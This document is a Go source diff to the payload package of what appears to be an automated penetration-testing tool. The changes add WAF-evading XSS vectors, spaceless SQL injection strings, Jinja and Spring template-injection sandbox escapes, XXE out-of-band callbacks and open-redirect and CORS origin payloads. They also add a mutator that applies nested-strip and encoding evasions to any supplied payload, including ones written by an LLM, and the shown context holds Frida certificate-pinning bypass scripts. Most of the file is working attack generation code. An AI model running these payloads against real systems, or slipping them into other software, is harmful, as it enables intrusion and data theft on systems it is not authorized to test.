@@ -3,6 +3,7 @@ package payload
 import (
 	"encoding/base64"
 	"fmt"
+	"sort"
 	"strings"
 	"unicode/utf16"
 )
@@ -10,16 +11,17 @@ import (
 // AdaptiveSpec describes the observed target context and failure/WAF signature used to
 // dynamically synthesize non-static evasion & context-breakout payloads.
 type AdaptiveSpec struct {
-	VulnClass      string `json:"vuln_class"` // xss|sqli|rce|ssti|traversal|ssrf|xxe|deserialization|auth_bypass|prototype_pollution|crlf
-	Context        string `json:"context"`    // html_text|html_attr|html_attr_dq|html_attr_sq|html_attr_unquoted|js_string|js_string_dq|js_template|uri_attr|sql_int|sql_str|cmd_posix|cmd_win|path|template
-	WAFVendor      string `json:"waf_vendor"` // cloudflare|modsecurity|aws_waf|imperva|akamai|safeline|btwaf|""
-	StackHint      string `json:"stack_hint"` // php|python|node|java|go|dotnet|mysql|postgres|mssql|sqlite|mongo|oracle
-	CSPHeader      string `json:"csp_header"`
-	BaseValue      string `json:"base_value"`
-	Nonce          string `json:"nonce"`
-	TargetHost     string `json:"target_host"`
-	CallbackURL    string `json:"callback_url"`
-	SurvivingChars string `json:"surviving_chars"`
+	VulnClass      string   `json:"vuln_class"` // xss|sqli|rce|ssti|traversal|ssrf|xxe|deserialization|auth_bypass|prototype_pollution|crlf
+	Context        string   `json:"context"`    // html_text|html_attr|html_attr_dq|html_attr_sq|html_attr_unquoted|js_string|js_string_dq|js_template|uri_attr|sql_int|sql_str|cmd_posix|cmd_win|path|template
+	WAFVendor      string   `json:"waf_vendor"` // cloudflare|modsecurity|aws_waf|imperva|akamai|safeline|btwaf|""
+	StackHint      string   `json:"stack_hint"` // php|python|node|java|go|dotnet|mysql|postgres|mssql|sqlite|mongo|oracle
+	CSPHeader      string   `json:"csp_header"`
+	BaseValue      string   `json:"base_value"`
+	Nonce          string   `json:"nonce"`
+	TargetHost     string   `json:"target_host"`
+	CallbackURL    string   `json:"callback_url"`
+	SurvivingChars string   `json:"surviving_chars"`
+	BlockedTokens  []string `json:"blocked_tokens,omitempty"`
 }
 
 // DetectXSSContext classifies where an HTTP reflection canary landed (html_text, html_attr_dq,
@@ -93,9 +95,10 @@ func DetectXSSContext(body, marker string) (ctxType string, surviving string) {
 
 // AdaptiveCandidate represents a synthesized probe payload paired with its mutation rationale.
 type AdaptiveCandidate struct {
-	Payload   string `json:"payload"`
-	Technique string `json:"technique"`
-	Context   string `json:"context,omitempty"`
+	Payload        string `json:"payload"`
+	Technique      string `json:"technique"`
+	Context        string `json:"context,omitempty"`
+	ConstraintsMet bool   `json:"constraints_met,omitempty"`
 }
 
 // SynthesizeAdaptivePayloads dynamically generates context-aware, WAF-adapted, and stack-tuned
@@ -312,6 +315,9 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 		add(`O:8:"stdClass":1:{s:5:"artex";s:8:"`+nonce+`";}`, "php_unserialize_probe", "raw")
 	case "xxe":
 		oob := spec.CallbackURL
+		if oob == "" && spec.TargetHost != "" {
+			oob = "http://" + spec.TargetHost + "/" + nonce
+		}
 		if oob == "" {
 			oob = "http://127.0.0.1:9/" + nonce
 		}
@@ -338,19 +344,30 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 		if host == "" {
 			host = "trusted.local"
 		}
-		add("https://evil.example/"+nonce, "external_https_redirect", "url")
-		add("//evil.example/"+nonce, "protocol_relative_redirect", "url")
-		add("https://"+host+"@evil.example/"+nonce, "userinfo_at_redirect", "url")
-		add("https://evil.example\\@"+host+"/"+nonce, "backslash_authority_redirect", "url")
-		add(`/\evil.example/`+nonce, "slash_backslash_redirect", "url")
+		cbHost := "callback.invalid"
+		if cb := strings.TrimSpace(spec.CallbackURL); cb != "" {
+			cbHost = strings.TrimPrefix(strings.TrimPrefix(strings.TrimSuffix(cb, "/"), "https://"), "http://")
+			if i := strings.IndexByte(cbHost, '/'); i >= 0 {
+				cbHost = cbHost[:i]
+			}
+		}
+		add("https://"+cbHost+"/"+nonce, "external_https_redirect", "url")
+		add("//"+cbHost+"/"+nonce, "protocol_relative_redirect", "url")
+		add("https://"+host+"@"+cbHost+"/"+nonce, "userinfo_at_redirect", "url")
+		add("https://"+cbHost+"\\@"+host+"/"+nonce, "backslash_authority_redirect", "url")
+		add(`/\`+cbHost+`/`+nonce, "slash_backslash_redirect", "url")
 	case "cors":
 		host := strings.TrimSpace(spec.TargetHost)
 		if host == "" {
 			host = "example.com"
 		}
-		add("https://evil.example", "arbitrary_origin", "header")
+		cbOrigin := "https://callback.invalid"
+		if cb := strings.TrimSpace(spec.CallbackURL); cb != "" {
+			cbOrigin = strings.TrimRight(cb, "/")
+		}
+		add(cbOrigin, "arbitrary_origin", "header")
 		add("null", "null_origin", "header")
-		add("https://"+host+".evil.example", "prefix_suffix_origin", "header")
+		add("https://"+host+".invalid", "prefix_suffix_origin", "header")
 		add("https://sub"+host, "unanchored_suffix_origin", "header")
 	case "graphql":
 		add(`{"query":"{__schema{queryType{name} types{name fields{name}}}}"}`, "graphql_introspection", "graphql")
@@ -395,6 +412,182 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 	case "android_frida":
 		add(`Java.perform(function(){var T=Java.use('com.android.org.conscrypt.TrustManagerImpl');T.verifyChain.implementation=function(a){return a;};});`, "frida_trustmanager_pinning_bypass", "frida")
 		add(`Java.perform(function(){var C=Java.use('okhttp3.CertificatePinner');C.check.overload('java.lang.String','java.util.List').implementation=function(){};});`, "frida_okhttp3_pinning_bypass", "frida")
+	}
+	// Inject constraint-resilient alternate syntax vectors for core web/template/SQL classes
+	// without colliding with primary switch cases above.
+	switch cls {
+	case "xss":
+		add(`"><details/open/ontoggle=confirm(1)>`, "html_details_slash_ontoggle", "html")
+		add(`"><svg><animate onbegin=confirm(1) attributeName=x dur=1s>`, "svg_animate_onbegin", "html")
+		add(`<button popovertarget=x>x</button><div popover id=x onbeforetoggle=confirm(1)>`, "html5_popover_beforetoggle", "html")
+		add(`"><img src=x onerror=alert`+"`"+nonce+"`"+`>`, "noparen_backtick_template_call", "html")
+		add(`throw/**/onerror=alert,'`+nonce+`'`, "js_throw_onerror_noparen", "js")
+		add(`Reflect.apply(confirm,null,[1])`, "js_reflect_apply_obfuscated", "js")
+		add(`<form id=x><input name=y></form>`, "dom_clobber_gadget_probe", "csp")
+	case "sqli":
+		add(`1/**/OR/**/1=1`, "sqli_comment_spaceless", "sql")
+		add(`1%0aOR%0a1=1`, "sqli_newline_spaceless", "sql")
+		add(`0/**/UNION/**/ALL/**/SELECT/**/1,2,3`, "sqli_union_comment_spaceless", "sql")
+		add(`1 AND (SELECT CASE WHEN (1=1) THEN 1 ELSE 1/0 END)=1`, "sqli_error_case_oracle", "sql")
+	case "ssti":
+		add(`{{lipsum|attr('\x5f\x5fglobals\x5f\x5f')}}`, "jinja_attr_hex_underscore_bypass", "template")
+		add(`{{request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')}}`, "jinja_attr_nodot_nobrack", "template")
+		add(`__${T(java.lang.Runtime)}__::.x`, "spring_spel_path_eval", "template")
+	}
+	return filterAdaptiveByConstraints(out, spec)
+}
+
+func filterAdaptiveByConstraints(in []AdaptiveCandidate, spec AdaptiveSpec) []AdaptiveCandidate {
+	if len(in) == 0 {
+		return in
+	}
+	var blocked []string
+	for _, b := range spec.BlockedTokens {
+		lb := strings.ToLower(strings.TrimSpace(b))
+		if lb == "" || lb == "baseline" || lb == "post_form" || lb == "post_json" || lb == "json_unicode" {
+			continue
+		}
+		blocked = append(blocked, lb)
+	}
+	// When SurvivingChars was measured from reflection output (subset of metacharacters),
+	// track which metacharacters were stripped so incompatible payloads are flagged & demoted.
+	survSet := strings.TrimSpace(spec.SurvivingChars)
+	checkSurv := survSet != ""
+	trackedMetachars := []byte{'"', '\'', '<', '>', '`', '(', ')'}
+	strippedMetachars := make([]byte, 0, len(trackedMetachars))
+	if checkSurv {
+		for _, ch := range trackedMetachars {
+			if strings.IndexByte(survSet, ch) < 0 {
+				strippedMetachars = append(strippedMetachars, ch)
+			}
+		}
+	}
+
+	for i := range in {
+		lowP := strings.ToLower(in[i].Payload)
+		clean := true
+		for _, bt := range blocked {
+			if strings.Contains(lowP, bt) {
+				clean = false
+				break
+			}
+		}
+		if clean && checkSurv && len(strippedMetachars) > 0 && in[i].Context != "json" && in[i].Context != "header" && in[i].Context != "adb" && in[i].Context != "frida" {
+			for _, missing := range strippedMetachars {
+				if strings.IndexByte(in[i].Payload, missing) >= 0 {
+					// Escaped forms (\u003c / &#x3c;) do not contain raw metacharacters and still satisfy survival.
+					clean = false
+					break
+				}
+			}
+		}
+		in[i].ConstraintsMet = clean
+	}
+	sort.SliceStable(in, func(i, j int) bool {
+		if in[i].ConstraintsMet != in[j].ConstraintsMet {
+			return in[i].ConstraintsMet
+		}
+		return false
+	})
+	return in
+}
+
+// MutateForConstraints procedurally generates constraint-adapted variations (delimiter swaps,
+// whitespace swaps, nested strip-filter bypasses, Unicode/entity/backslash encodings) from any
+// caller-supplied raw payload list (including arbitrary LLM-authored custom payloads) without
+// needing external static files.
+func MutateForConstraints(rawPayloads []string, spec AdaptiveSpec) []AdaptiveCandidate {
+	var out []AdaptiveCandidate
+	seen := map[string]bool{}
+	add := func(p, tech string) {
+		p = strings.TrimSpace(p)
+		if p == "" || seen[p] {
+			return
+		}
+		seen[p] = true
+		out = append(out, AdaptiveCandidate{
+			Payload:   p,
+			Technique: tech,
+			Context:   spec.Context,
+		})
+	}
+	tracks := SelectAdaptiveTransformTracks(spec.BlockedTokens, spec.SurvivingChars, spec.VulnClass)
+	for _, raw := range rawPayloads {
+		raw = strings.TrimSpace(raw)
+		if raw == "" {
+			continue
+		}
+		add(raw, "custom_raw")
+		// Procedural whitespace & nested-strip mutations
+		if strings.Contains(raw, " ") {
+			add(strings.ReplaceAll(raw, " ", "/**/"), "procedural_comment_ws")
+			add(strings.ReplaceAll(raw, " ", "%09"), "procedural_tab_ws")
+			add(strings.ReplaceAll(raw, " ", "/"), "procedural_slash_ws")
+		}
+		for _, bt := range spec.BlockedTokens {
+			bt = strings.TrimSpace(bt)
+			if len(bt) >= 3 && strings.Contains(strings.ToLower(raw), strings.ToLower(bt)) {
+				mid := len(bt) / 2
+				nested := bt[:mid] + bt + bt[mid:]
+				add(strings.ReplaceAll(raw, bt, nested), "procedural_nested_strip_evasion")
+			}
+		}
+		for ti, seq := range tracks {
+			if ti >= 4 {
+				break
+			}
+			enc := TransformWebPayload(raw, seq...)
+			if enc != "" && enc != raw {
+				add(enc, "procedural_enc_"+strings.Join(seq, "+"))
+			}
+		}
+	}
+	return filterAdaptiveByConstraints(out, spec)
+}
+
+// ExtractInlinePayloadsFromPATT optionally extracts executable code-block and Intruder
+// lines from in-memory PayloadsAllTheThings search hits as AdaptiveCandidates.
+// Returns nil safely when hits is empty (zero hard dependency on PATT).
+func ExtractInlinePayloadsFromPATT(hits []PATTHit, maxPerHit int) []AdaptiveCandidate {
+	if len(hits) == 0 {
+		return nil
+	}
+	if maxPerHit <= 0 {
+		maxPerHit = 3
+	}
+	var out []AdaptiveCandidate
+	seen := map[string]bool{}
+	for _, h := range hits {
+		added := 0
+		lines := strings.Split(strings.ReplaceAll(h.Snippet, "\r\n", "\n"), "\n")
+		inFence := false
+		for _, line := range lines {
+			tr := strings.TrimSpace(line)
+			if strings.HasPrefix(tr, "```") || strings.HasPrefix(tr, "~~~") {
+				inFence = !inFence
+				continue
+			}
+			if tr == "" || tr == "..." || strings.HasPrefix(tr, "#") || strings.HasPrefix(tr, "- ") || strings.HasPrefix(tr, "* ") {
+				continue
+			}
+			if !h.IsWordlist && !inFence && !strings.ContainsAny(tr, "<>{}$'\"=()/;") {
+				continue
+			}
+			if len(tr) > 320 || seen[tr] {
+				continue
+			}
+			seen[tr] = true
+			out = append(out, AdaptiveCandidate{
+				Payload:        tr,
+				Technique:      "patt_extracted:" + h.Slug,
+				Context:        h.Category,
+				ConstraintsMet: true,
+			})
+			added++
+			if added >= maxPerHit {
+				break
+			}
+		}
 	}
 	return out
 }
